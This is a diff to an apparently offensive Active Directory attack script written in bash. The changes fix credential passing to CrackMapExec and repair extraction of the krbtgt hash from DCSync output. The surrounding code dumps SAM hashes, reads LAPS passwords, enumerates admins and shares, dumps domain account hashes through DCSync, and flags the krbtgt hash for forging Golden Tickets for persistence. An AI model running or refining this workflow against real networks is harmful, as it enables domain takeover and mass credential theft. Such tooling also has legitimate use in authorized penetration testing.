@@ -54,16 +54,18 @@ echo "User    : ${AD_USER:-<anonymous>}"
 echo "Output  : $OUT"
 echo
 
-# Build auth flags for impacket tools
-AUTH_FLAGS=""
-CME_FLAGS=""
+# Build CrackMapExec auth flags as an array, not a flat string - a flat
+# string expanded unquoted later (for word-splitting) turns any embedded
+# quote characters into literal parts of the argument instead of shell
+# quoting, so a password like P@ssw0rd! would actually be sent to
+# crackmapexec as the 11-character literal string 'P@ssw0rd!' (with the
+# quote marks included), breaking authentication silently.
+CME_FLAGS=()
 if [[ -n "$AD_HASH" ]]; then
-    AUTH_FLAGS="-hashes :$AD_HASH"
-    CME_FLAGS="-H $AD_HASH"
+    CME_FLAGS=(-H "$AD_HASH")
     info "Using Pass-the-Hash authentication"
 elif [[ -n "$AD_PASS" ]]; then
-    AUTH_FLAGS="-password '$AD_PASS'"
-    CME_FLAGS="-p '$AD_PASS'"
+    CME_FLAGS=(-p "$AD_PASS")
     info "Using password authentication"
 else
     warn "No credentials — attempting null/anonymous sessions only"
@@ -110,7 +112,7 @@ info "Enumerating users via Kerberos (no lockout risk)..."
 # CrackMapExec user enum (with creds)
 if [[ -n "$AD_USER" ]] && command -v crackmapexec >/dev/null 2>&1; then
     crackmapexec smb "$DC_IP" \
-        -u "$AD_USER" $CME_FLAGS \
+        -u "$AD_USER" "${CME_FLAGS[@]}" \
         --users 2>/dev/null >> "$OUT/01_users.txt" || true
 fi
 
@@ -196,25 +198,25 @@ if [[ -n "$AD_USER" ]] && command -v crackmapexec >/dev/null 2>&1; then
     info "Running CrackMapExec SMB recon..."
     {
         echo "=== Shares ==="
-        crackmapexec smb "$DC_IP" -u "$AD_USER" $CME_FLAGS --shares 2>/dev/null
+        crackmapexec smb "$DC_IP" -u "$AD_USER" "${CME_FLAGS[@]}" --shares 2>/dev/null
         echo
         echo "=== Password Policy ==="
-        crackmapexec smb "$DC_IP" -u "$AD_USER" $CME_FLAGS --pass-pol 2>/dev/null
+        crackmapexec smb "$DC_IP" -u "$AD_USER" "${CME_FLAGS[@]}" --pass-pol 2>/dev/null
         echo
         echo "=== Local Admins ==="
-        crackmapexec smb "$DC_IP" -u "$AD_USER" $CME_FLAGS --local-auth --sam 2>/dev/null
+        crackmapexec smb "$DC_IP" -u "$AD_USER" "${CME_FLAGS[@]}" --local-auth --sam 2>/dev/null
     } | tee "$OUT/04_smb_enum.txt"
 
     info "Running LDAP enumeration..."
     {
         echo "=== Domain Admins ==="
-        crackmapexec ldap "$DC_IP" -u "$AD_USER" $CME_FLAGS --groups 2>/dev/null | grep -i admin
+        crackmapexec ldap "$DC_IP" -u "$AD_USER" "${CME_FLAGS[@]}" --groups 2>/dev/null | grep -i admin
         echo
         echo "=== LAPS ==="
-        crackmapexec ldap "$DC_IP" -u "$AD_USER" $CME_FLAGS -M laps 2>/dev/null
+        crackmapexec ldap "$DC_IP" -u "$AD_USER" "${CME_FLAGS[@]}" -M laps 2>/dev/null
         echo
         echo "=== Admin Count ==="
-        crackmapexec ldap "$DC_IP" -u "$AD_USER" $CME_FLAGS --admin-count 2>/dev/null
+        crackmapexec ldap "$DC_IP" -u "$AD_USER" "${CME_FLAGS[@]}" --admin-count 2>/dev/null
     } | tee "$OUT/04_ldap_enum.txt"
 fi
 
@@ -288,8 +290,12 @@ if [[ -n "$AD_USER" ]]; then
     HASH_COUNT=$(grep -c ':::' "$OUT/06_dcsync_hashes.txt" 2>/dev/null || echo 0)
     if [[ "$HASH_COUNT" -gt 0 ]]; then
         hit "DCSync successful! $HASH_COUNT account hashes dumped → $OUT/06_dcsync_hashes.txt"
-        # Extract krbtgt hash for Golden Ticket
-        KRBTGT_HASH=$(grep '^krbtgt:' "$OUT/06_dcsync_hashes.txt" | cut -d: -f4 | head -n1)
+        # Extract krbtgt hash for Golden Ticket. secretsdump -just-dc
+        # output prefixes each line with the NetBIOS domain name, e.g.
+        # "CORP.LOCAL\krbtgt:502:...", so an anchored '^krbtgt:' pattern
+        # never matches - this used to silently produce an empty hash
+        # every time even on a fully successful DCSync.
+        KRBTGT_HASH=$(grep -i 'krbtgt:' "$OUT/06_dcsync_hashes.txt" | cut -d: -f4 | head -n1)
         if [[ -n "$KRBTGT_HASH" ]]; then
             hit "KRBTGT hash: $KRBTGT_HASH"
             echo "  → Can forge Golden Ticket! Save this for persistence."
